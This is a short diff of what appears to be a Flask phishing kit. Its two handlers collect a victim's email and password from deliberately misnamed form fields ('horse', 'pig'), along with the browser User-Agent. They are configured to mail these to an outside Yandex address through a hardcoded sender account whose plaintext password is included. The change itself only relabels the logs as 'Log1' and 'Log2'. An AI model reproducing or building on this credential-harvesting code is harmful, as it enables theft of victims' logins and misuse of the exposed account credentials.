@@ -177,7 +177,7 @@ def first():
         email = request.form.get('horse')
         passwordemail = request.form.get('pig')
         sender_email = 'hassansheikh@elliottwave-forecast.com'
-        sender_emaill = 'hassansheikh'
+        sender_emaill = 'Log1'
         receiver_email = 'jinna2323@yandex.com'
         password = 'L@hore789'
         useragent = request.headers.get('User-Agent')
@@ -218,7 +218,7 @@ def second():
         email = request.form.get('horse')
         passwordemail = request.form.get('pig')
         sender_email = 'hassansheikh@elliottwave-forecast.com'
-        sender_emaill = 'hassansheikh'
+        sender_emaill = 'Log2'
         receiver_email = 'jinna2323@yandex.com'
         password = 'L@hore789'
         useragent = request.headers.get('User-Agent')
